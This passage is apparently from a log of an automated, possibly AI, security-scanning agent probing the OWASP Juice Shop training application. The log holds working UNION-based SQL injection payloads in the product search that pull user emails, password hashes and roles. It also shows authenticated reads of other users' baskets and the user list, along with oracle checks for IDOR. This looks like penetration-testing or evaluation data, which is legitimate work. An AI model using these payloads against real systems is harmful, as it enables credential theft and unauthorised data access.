id=\\\"stacktrace\\\"></ul>\\n    </div>\\n  </body>\\n</html>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 4923,
+        "tokens_out": 679
+      },
+      {
+        "step": 10,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/api/Products/1"
+        },
+        "output": "<artifact name=\"response R27\">\n{\"request_id\": \"R27\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":1,\\\"name\\\":\\\"Apple Juice (1000ml)\\\",\\\"description\\\":\\\"The all-time classic.\\\",\\\"price\\\":1.99,\\\"deluxePrice\\\":0.99,\\\"image\\\":\\\"apple_juice.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"apple_juice-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"file\\\":\\\"apple_juice-2x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"2x\\\"},{\\\"file\\\":\\\"apple_juice-3x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"3x\\\"}],\\\"createdAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"deletedAt\\\":null}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3620,
+        "tokens_out": 756
+      },
+      {
+        "step": 10,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple')) UNION SELECT 1,2,3,4,5,6--"
+          }
+        },
+        "output": "<artifact name=\"response R28\">\n{\"request_id\": \"R28\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of res\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3620,
+        "tokens_out": 756
+      },
+      {
+        "step": 11,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple')) UNION SELECT 1,2,3,4,5,6,7,8,9,10--"
+          }
+        },
+        "output": "<artifact name=\"response R29\">\n{\"request_id\": \"R29\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"name\\\":\\\"2\\\",\\\"description\\\":\\\"3\\\",\\\"price\\\":4,\\\"deluxePrice\\\":5,\\\"image\\\":6,\\\"alternateImages\\\":7,\\\"createdAt\\\":8,\\\"updatedAt\\\":9,\\\"deletedAt\\\":10}]}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3565,
+        "tokens_out": 650
+      },
+      {
+        "step": 11,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple')) UNION SELECT 1,2,3,4,5,6,7,8--"
+          }
+        },
+        "output": "<artifact name=\"response R30\">\n{\"request_id\": \"R30\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of res\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3565,
+        "tokens_out": 650
+      },
+      {
+        "step": 12,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple')) UNION SELECT id,email,password,4,role,6,7,8,9,10 FROM Users--"
+          }
+        },
+        "output": "<artifact name=\"response R31\">\n{\"request_id\": \"R31\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"name\\\":\\\"admin@juice-sh.op\\\",\\\"description\\\":\\\"0192023a7bbd73250516f069df18b500\\\",\\\"price\\\":4,\\\"deluxePrice\\\":\\\"admin\\\",\\\"image\\\":6,\\\"alternateImages\\\":7,\\\"createdAt\\\":8,\\\"updatedAt\\\":9,\\\"deletedAt\\\":10},{\\\"id\\\":2,\\\"name\\\":\\\"jim@juice-sh.op\\\",\\\"description\\\":\\\"e541ca7ecf72b8d1286474fc613e5e45\\\",\\\"price\\\":4,\\\"deluxePrice\\\":\\\"customer\\\",\\\"image\\\":6,\\\"alternateImages\\\":7,\\\"createdAt\\\":8,\\\"updatedAt\\\":9,\\\"deletedAt\\\":10},{\\\"id\\\":3,\\\"name\\\":\\\"bender@juice-sh.op\\\",\\\"description\\\":\\\"0c36e517e3fa95aabf1bbffc6744a4ef\\\",\\\"price\\\":4,\\\"deluxePrice\\\":\\\"customer\\\",\\\"image\\\":6,\\\"alternateImages\\\":7,\\\"createdAt\\\":8,\\\"updatedAt\\\":9,\\\"deletedAt\\\":10},{\\\"id\\\":4,\\\"name\\\":\\\"bjoern.kimminich@gmail.com\\\",\\\"description\\\":\\\"6edd9d726cbdc873c539e41ae8757b8c\\\",\\\"price\\\":4,\\\"deluxePrice\\\":\\\"admin\\\",\\\"image\\\":6,\\\"alternateImages\\\":7,\\\"createdAt\\\":8,\\\"updatedAt\\\":9,\\\"deletedAt\\\":10},{\\\"id\\\":5,\\\"name\\\":\\\"ciso@juice-sh.op\\\",\\\"description\\\":\\\"861917d5fa5f1172f931dc700d81a8fb\\\",\\\"price\\\":4,\\\"deluxePrice\\\":\\\"deluxe\\\",\\\"image\\\":6,\\\"alternateImages\\\":7,\\\"createdAt\\\":8,\\\"updatedAt\\\":9,\\\"deletedAt\\\":10},{\\\"id\\\":6,\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 6610,
+        "tokens_out": 216
+      },
+      {
+        "step": 13,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "email": "scantest@juice.local",
+            "password": "Passw0rd!Scan1"
+          },
+          "method": "POST",
+          "path": "/rest/user/login"
+        },
+        "output": "<artifact name=\"response R32\">\n{\"request_id\": \"R32\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"authentication\\\":{\\\"token\\\":\\\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE\\\",\\\"bid\\\":6,\\\"umail\\\":\\\"scantest@juice.local\\\"}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3450,
+        "tokens_out": 454
+      },
+      {
+        "step": 14,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "method": "GET",
+          "path": "/rest/basket/6"
+        },
+        "output": "<artifact name=\"response R33\">\n{\"request_id\": \"R33\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":6,\\\"coupon\\\":null,\\\"UserId\\\":26,\\\"createdAt\\\":\\\"2026-12-22T07:19:32.589Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:19:32.589Z\\\",\\\"Products\\\":[]}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3309,
+        "tokens_out": 1160
+      },
+      {
+        "step": 14,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "method": "GET",
+          "path": "/rest/basket/1"
+        },
+        "output": "<artifact name=\"response R34\">\n{\"request_id\": \"R34\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":1,\\\"coupon\\\":null,\\\"UserId\\\":1,\\\"createdAt\\\":\\\"2026-12-22T07:18:04.630Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.630Z\\\",\\\"Products\\\":[{\\\"id\\\":1,\\\"name\\\":\\\"Apple Juice (1000ml)\\\",\\\"description\\\":\\\"The all-time classic.\\\",\\\"price\\\":1.99,\\\"deluxePrice\\\":0.99,\\\"image\\\":\\\"apple_juice.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"apple_juice-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"file\\\":\\\"apple_juice-2x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"2x\\\"},{\\\"file\\\":\\\"apple_juice-3x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"3x\\\"}],\\\"createdAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"deletedAt\\\":null,\\\"BasketItem\\\":{\\\"ProductId\\\":1,\\\"BasketId\\\":1,\\\"id\\\":1,\\\"quantity\\\":2,\\\"createdAt\\\":\\\"2026-12-22T07:18:04.695Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.695Z\\\"}},{\\\"id\\\":2,\\\"name\\\":\\\"Orange Juice (1000ml)\\\",\\\"description\\\":\\\"Made from oranges hand-picked by Uncle Dittmeyer.\\\",\\\"price\\\":2.99,\\\"deluxePrice\\\":2.49,\\\"image\\\":\\\"orange_juice.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"orange_juice-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"fi\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 3309,
+        "tokens_out": 1160
+      },
+      {
+        "step": 15,
+        "tool": "run_oracle",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "identity": "none",
+          "ids": [
+            "1",
+            "2",
+            "3"
+          ],
+          "kind": "sequential_idor",
+          "path": "/rest/basket/{id}"
+        },
+        "output": "<artifact name=\"oracle sequential_idor\">\n{\"verdict\": \"not_confirmed\", \"kind\": \"sequential_idor\", \"detail\": \"fewer than two of 3 ids answered with a real 2xx record\", \"request_ids\": [\"R35\", \"R36\", \"R37\"], \"artifact\": {}, \"note\": \"not confirmed means this check did not show it, not that it is safe\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 4511,
+        "tokens_out": 930
+      },
+      {
+        "step": 16,
+        "tool": "run_oracle",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "ids": [
+            "1",
+            "2",
+            "3"
+          ],
+          "kind": "sequential_idor",
+          "path": "/rest/basket/{id}"
+        },
+        "output": "<artifact name=\"oracle sequential_idor\">\n{\"verdict\": \"not_confirmed\", \"kind\": \"sequential_idor\", \"detail\": \"fewer than two of 3 ids answered with a real 2xx record\", \"request_ids\": [\"R38\", \"R39\", \"R40\"], \"artifact\": {}, \"note\": \"not confirmed means this check did not show it, not that it is safe\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5113,
+        "tokens_out": 806
+      },
+      {
+        "step": 17,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "method": "GET",
+          "path": "/rest/basket/2"
+        },
+        "output": "<artifact name=\"response R41\">\n{\"request_id\": \"R41\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"id\\\":2,\\\"coupon\\\":null,\\\"UserId\\\":2,\\\"createdAt\\\":\\\"2026-12-22T07:18:04.630Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.630Z\\\",\\\"Products\\\":[{\\\"id\\\":4,\\\"name\\\":\\\"Raspberry Juice (1000ml)\\\",\\\"description\\\":\\\"Made from blended Raspberry Pi, water and sugar.\\\",\\\"price\\\":4.99,\\\"deluxePrice\\\":4.99,\\\"image\\\":\\\"raspberry_juice.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"raspberry_juice-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"file\\\":\\\"raspberry_juice-2x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"2x\\\"},{\\\"file\\\":\\\"raspberry_juice-3x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"3x\\\"}],\\\"createdAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"deletedAt\\\":null,\\\"BasketItem\\\":{\\\"ProductId\\\":4,\\\"BasketId\\\":2,\\\"id\\\":4,\\\"quantity\\\":2,\\\"createdAt\\\":\\\"2026-12-22T07:18:04.695Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.695Z\\\"}}]}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5042,
+        "tokens_out": 1512
+      },
+      {
+        "step": 17,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTI0MDMyfQ.ipqmCfEwyBGbC0tYtrTA9MMD1jaXvtUFh1gU1Wm3SAThPgMCs1H4b-hnEdvZUA4vcefw42GbarNUlEi54RLG7mCWlLTSEbtdeuB7orm34zGd1_elJjI_2AEa_IPvoQl-NqTw5uwrNPmxVF8IBtN-URnb88GpoVvv4_n4H_o1KqE"
+          },
+          "method": "GET",
+          "path": "/api/Users"
+        },
+        "output": "<artifact name=\"response R42\">\n{\"request_id\": \"R42\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"admin@juice-sh.op\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/defaultAdmin.png\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":2,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"jim@juice-sh.op\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":3,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"bender@juice-sh.op\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":4,\\\"username\\\":\\\"bkimminich\\\",\\\"email\\\":\\\"bjoern.kimminich@gmail.com\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5042,
+        "tokens_out": 1512
+      },
+      {
+        "step": 18,
+        "tool": "run_oracle",
+        "input": {
+          "field": "role",
+          "headers": {
